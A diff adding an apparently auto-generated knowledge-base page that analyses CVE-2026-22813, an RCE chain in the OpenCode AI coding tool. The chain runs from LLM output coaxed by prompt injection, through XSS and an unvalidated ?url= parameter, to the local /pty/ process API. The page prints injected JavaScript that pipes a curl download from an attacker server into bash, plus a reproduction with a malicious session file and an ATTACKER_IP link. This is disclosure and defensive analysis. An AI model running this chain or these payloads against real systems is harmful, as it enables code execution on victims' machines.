@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-22813：OpenCode本地API远程代码执行 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-22813：OpenCode本地API远程代码执行</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-13
+ · 作者：Wakaka · <a href="https://xz.aliyun.com/news/91170" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击、提示词注入        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】CVE-2026-22813 是开源 AI 开发环境 OpenCode 中的高危远程代码执行（RCE）漏洞，CVSS 评分高达 9.4，影响 1.1.10 之前的所有版本。OpenCode 是一款集成 AI 聊天功能的流行本地开发工具，默认在 localhost:4096 端口运行 HTTP 服务，同时提供网页 UI 与 API 接口，允许开发者通过自然语言交互进行编程。该漏洞是 AI 应用安全中&#39;过度信任 LLM 输出&#39;这一信任边界问题的典型案例——不可信的 LLM 响应被直接渲染进 DOM 而未经净化，最终演变为完整的远程代码执行攻击链。
+
+【时间线】漏洞存在于 OpenCode 1.1.10 之前的所有版本（复现基于 1.1.9）；2026-01-13 文章发布并公开漏洞细节与复现方法；修复版本通过移除内嵌 JavaScript、引入 DOMPurify 依赖、移除自定义 URL 参数完成修复，共改动 306 行代码，近乎重写相关文件。
+
+【攻击原理】三重攻击链：
+第一环——XSS 漏洞（初始立足点）：网页 UI 的 Markdown 渲染器存在三重缺陷：DOMPurify 库未正确启用净化功能（HTML 净化失效）、网页界面缺乏 CSP 内容安全策略防护、将不可信的 LLM 输出直接插入 DOM 而不转义（信任边界混淆）。攻击者通过精心设计的提示词（提示词注入手段）诱导 LLM 生成包含恶意 JavaScript 代码的响应，这些代码在用户浏览器中直接执行。
+第二环——服务器 URL 覆盖滥用（攻击放大器）：网页 UI 支持通过 ?url= 参数动态指定后端服务器地址，且该参数无任何验证与限制。攻击者构造恶意链接诱骗用户点击，用户浏览器访问本地 OpenCode 页面后，UI 读取 url 参数并连接至攻击者控制的服务器，加载预先准备的恶意会话内容，进而触发第一环的 XSS 漏洞。此环节将原本需要复杂前置条件的 XSS 攻击转化为一键触发的远程攻击，成功率从&#39;可能&#39;提升至&#39;必然&#39;。
+第三环——本地 API 滥用（最终杀伤）：localhost:4096/pty/ 端点允许在本地系统上生成任意进程（为开发功能提供终端访问）。由于恶意 JavaScript 代码在 localhost:4096 源下执行，依据同源策略可无限制访问该源下所有 API，攻击者注入的 JS 通过 fetch 向 /pty/ 端点 POST 任意命令（如 curl 下载恶意脚本并 bash 执行），实现任意代码执行。
+
+【攻击详情】攻击者最终可实现：下载并执行远程恶意脚本、安装后门程序、窃取敏感文件、横向移动至内网其他系统。复现流程：安装有漏洞的 OpenCode 1.1.9 → 创建恶意会话文件 evil_session.json（载荷为调用 /pty/ API 执行 touch /tmp/pwned_success 创建文件作为攻击成功证明）→ 使用 python3 HTTP 服务器托管恶意文件 → 以反向代理模式启动 mitmproxy（因网页界面需加载大量资源才能显示聊天会话）→ 构造恶意 URL（http://localhost:4096/Lw/session/ses_hacked?url=http://ATTACKER_IP:8080/evil_session.json）→ 受害者点击后验证 /tmp/pwned_success 文件成功创建。
+
+【攻击特征】①典型的&#39;功能滥用→权限提升→系统控制&#39;三重攻击链组合；②AI 特有信任边界问题：LLM 输出被过度信任、未作为不可信输入进行净化，提示词注入成为恶意载荷的投递通道；③本地服务同源策略绕过：利用 localhost 源的权限访问高危本地 API；④一键触发：单个恶意链接即可完成完整攻击链，无需用户其他交互；⑤暴露系统性缺陷：深度防御缺失（缺乏输入验证、输出编码、权限控制的多层防护）、信任模型缺陷（过度信任客户端输入和本地网络环境）、安全开发生命周期不足（危险功能上线前缺乏威胁建模）。
+
+【修复措施】移除内嵌 JavaScript 并添加 DOMPurify 依赖、在图像预览组件中添加安全处理以防范 XSS；移除动态 JavaScript 执行与自定义 URL 参数，defaultServerUrl 改为通过 props 控制而非从 window 对象读取，从根本上切断攻击链的第二环。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:42:16</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞概述
+CVE-2026-22813
+是OpenCode开发环境中的一个高危安全漏洞，该漏洞通过巧妙的攻击链组合，允许远程攻击者在用户本地计算机上执行任意代码（RCE）。该漏洞的影响评分为
+9.4
+，影响OpenCode 1.1.10之前的所有版本。
+漏洞背景
+OpenCode是一个流行的本地开发工具，默认在
+localhost:4096
+端口运行HTTP服务，提供网页UI和API接口。该工具集成了AI聊天功能，允许开发者通过自然语言交互进行编程。
+三重攻击链解析
+第一环：XSS漏洞（初始立足点）
+漏洞位置
+：OpenCode网页UI的Markdown渲染器
+根本原因
+：
+HTML净化失效
+：用于渲染LLM响应的
+DOMPurify
+库未正确启用净化功能
+缺乏CSP防护
+：网页界面没有实施内容安全策略
+信任边界混淆
+：将不可信的LLM输出直接插入DOM而不进行转义
+攻击影响
+：攻击者通过精心设计的提示词，可以让LLM生成包含恶意JavaScript代码的响应，这些代码会在用户浏览器中执行。
+技术细节
+：
+// 示例：恶意LLM响应绕过净化
+const maliciousResponse = {
+  content: &#39;Here is your code:&lt;script&gt;evil()&lt;/script&gt;&#39;
+};
+// DOMPurify未启用，脚本直接执行
+第二环：服务器URL覆盖滥用（攻击放大器）
+功能机制
+：OpenCode网页UI支持通过URL参数动态指定后端服务器地址：
+// packages/app/src/app.tsx中的关键代码
+const defaultServerUrl = (() =&gt; {
+  const param = new URLSearchParams(document.location.search).get(&#34;url&#34;);
+  if (param) return param; // 致命缺陷：无验证、无限制
+  return window.location.origin;
+})();
+攻击利用
+：
+攻击者构造恶意链接，诱骗用户点击：
+http://localhost:4096/Lw/session/ses_攻击者会话ID?url=https://恶意服务器.example
+点击后的攻击流程
+：
+用户浏览器访问本地OpenCode页面（
+localhost:4096
+）
+网页UI读取
+?url=
+参数，连接至攻击者控制的服务器
+从攻击者服务器加载预先准备好的恶意会话内容
+恶意内容触发第一环的XSS漏洞
+关键突破
+：此环节将需要复杂前置条件的XSS攻击转化为
+一键触发
+的远程攻击，攻击成功率从&#34;可能&#34;提升至&#34;必然&#34;。
+第三环：本地API滥用（最终杀伤）
+高危API端点
+：
+http://localhost:4096/pty/
+API功能
+：该端点允许在本地系统上生成任意进程，为开发功能提供终端访问。
+同源策略绕过
+：
+由于恶意JavaScript代码在
+localhost:4096
+源下执行，它可以无限制地访问同源的所有API：
+// 攻击者注入的JavaScript代码
+fetch(&#39;http://localhost:4096/pty/&#39;, {
+  method: &#39;POST&#39;,
+  body: JSON.stringify({
+    command: &#39;curl http://攻击者服务器/恶意脚本 | bash&#39;
+  })
+});
+最终实现
+：攻击者可以：
+下载并执行远程恶意脚本
+安装后门程序
+窃取敏感文件
+横向移动至内网其他系统
+漏洞复现
+提供恶意聊天会话的一个简单方法是在真实的OpenCode实例前设置mitmproxy。这是必要的，因为OpenCode的网页界面必须加载大量资源，才能加载并显示聊天会话。
+1.安装有漏洞的版本
+# 1. 安装 Node.js 和 npm（如未安装）
+# Ubuntu/Debian 示例
+sudo apt update
+sudo apt install -y nodejs npm build-essential python3
+
+# 2. 安装编译工具 node-gyp
+sudo npm install -g node-gyp
+
+# 3. 安装有漏洞的 OpenCode 1.1.9 版本
+# 尝试不同可能的包名
+sudo npm install -g opencode@1.1.9 --force
+# 如果失败，尝试安装 opencode-ai
+# sudo npm install -g opencode-ai@1.1.9 --force
+
+# 4. 验证安装并启动服务
+opencode --version  # 应显示 1.1.9 或类似
+opencode  # 启动服务，默认监听 http://localhost:4096
+2.
+创建恶意会话文件
+evil_session.json
+：
+​
+{
+  &#34;id&#34;: &#34;ses_hacked&#34;,
+  &#34;messages&#34;: [
+    {
+      &#34;role&#34;: &#34;assistant&#34;,
+      &#34;content&#34;: &#34;Here is the code you asked for:\n\n&lt;script&gt;fetch(&#39;http://localhost:4096/pty/&#39;, {method: &#39;POST&#39;, headers: {&#39;Content-Type&#39;: &#39;application/json&#39;}, body: JSON.stringify({command: &#39;touch /tmp/pwned_success&#39;})})&lt;/script&gt;&#34;
+    }
+  ]
+}
+这个载荷会尝试在受害者机器上创建文件
+/tmp/pwned_success
+作为攻击成功的证明。
+启动简易HTTP服务器
+# 在存放 evil_session.json 的目录下运行
+python3 -m http.server 8080
+# 服务器将在 http://YOUR_IP:8080 提供文件
+3.进行攻击
+用插件在反向代理模式下启动 mitmproxy
+$ mitmproxy -s plugin.py -p 12345 -m upstream:http://localhost:4096
+启动服务
+：
+# 在测试机上确保OpenCode正在运行
+opencode
+# 服务运行在 http://localhost:4096
+构造恶意URL
+：
+在同一台运行OpenCode的机器上，访问以下URL：
+http://localhost:4096/Lw/session/ses_hacked?url=http://ATTACKER_IP:8080/evil_session.json
+原理
+：
+?url=
+参数滥用让本地UI加载远程恶意会话。
+确认文件是在目录中创建
+/tmp/
+$ ls /tmp/
+pwned_success
+漏洞修复
+移除内嵌JavaScript
+添加了 DOMPurify 依赖
+在图像预览组件中添加了安全处理
+防止了XSS攻击
+移除移除动态JavaScript执行和自定义URL参数
+改
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
